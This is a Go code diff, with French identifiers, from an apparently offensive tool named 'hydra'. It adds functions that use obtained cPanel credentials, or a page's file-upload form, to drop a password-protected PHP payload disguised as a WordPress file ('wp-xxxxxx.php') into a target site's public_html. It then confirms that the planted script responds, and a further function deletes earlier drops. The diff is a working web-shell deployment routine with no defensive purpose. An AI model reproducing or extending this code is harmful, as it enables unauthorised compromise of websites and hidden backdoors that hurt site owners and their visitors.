@@ -9,7 +9,9 @@ import (
 	"strings"
 	"time"
 
+	"hydra/internal/cpanel"
 	"hydra/internal/ftp"
+	"hydra/internal/upload"
 )
 
 // Schema reste variable pour les tests.
@@ -133,4 +135,70 @@ func Envoyer(ctx context.Context, lien, de, vers, sujet, corps string) (string, 
 		return releve, fmt.Errorf("envoi refusé: %s", releve)
 	}
 	return releve, nil
+}
+
+// DeployerCPanel dépose la charge utile par l'API cPanel, dans public_html.
+func DeployerCPanel(ctx context.Context, cible string, preuves Preuves) (string, error) {
+	if preuves.Hote == "" || preuves.Utilisateur == "" || preuves.Secret == "" {
+		return "", fmt.Errorf("identifiants cPanel incomplets")
+	}
+	motDePasse := MotDePasse()
+	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
+	chemin, err := cpanel.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, "/public_html", nom, Charge(motDePasse))
+	if err != nil {
+		return "", err
+	}
+	relatif := strings.TrimPrefix(chemin, "/public_html")
+	lien := Schema + "://" + cible + relatif + "?pass=" + url.QueryEscape(motDePasse)
+	if err := verifier(ctx, lien); err != nil {
+		lien = "http://" + cible + relatif + "?pass=" + url.QueryEscape(motDePasse)
+		if err := verifier(ctx, lien); err != nil {
+			return "", fmt.Errorf("dépôt effectué mais script muet: %w", err)
+		}
+	}
+	return lien, nil
+}
+
+// SupprimerCPanel efface un dépôt précédent par l'API cPanel.
+func SupprimerCPanel(preuves Preuves, chemin string) {
+	if chemin == "" || preuves.Hote == "" || preuves.Utilisateur == "" || preuves.Secret == "" {
+		return
+	}
+	_ = cpanel.Supprimer(preuves.Hote, preuves.Utilisateur, preuves.Secret, "/public_html"+chemin)
+}
+
+// DeployerFormulaire dépose la charge utile par un formulaire d'envoi de fichier
+// présent sur la page de la preuve.
+func DeployerFormulaire(ctx context.Context, cible, cheminPage string) (string, error) {
+	if cheminPage == "" {
+		return "", fmt.Errorf("chemin de page absent")
+	}
+	adresse := Schema + "://" + cible + cheminPage
+	client := &http.Client{Timeout: 20 * time.Second}
+	demande, err := http.NewRequestWithContext(ctx, http.MethodGet, adresse, nil)
+	if err != nil {
+		return "", err
+	}
+	reponse, err := client.Do(demande)
+	if err != nil {
+		return "", err
+	}
+	defer reponse.Body.Close()
+	page, _ := io.ReadAll(io.LimitReader(reponse.Body, 512*1024))
+	base, _ := url.Parse(adresse)
+	formulaires := upload.Chercher(page, base)
+	if len(formulaires) == 0 {
+		return "", fmt.Errorf("aucun formulaire d'envoi de fichier")
+	}
+	motDePasse := MotDePasse()
+	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
+	depose, err := upload.Deposer(ctx, formulaires[0], nom, Charge(motDePasse))
+	if err != nil {
+		return "", err
+	}
+	lien := depose + "?pass=" + url.QueryEscape(motDePasse)
+	if err := verifier(ctx, lien); err != nil {
+		return "", fmt.Errorf("fichier déposé mais script muet: %w", err)
+	}
+	return lien, nil
 }
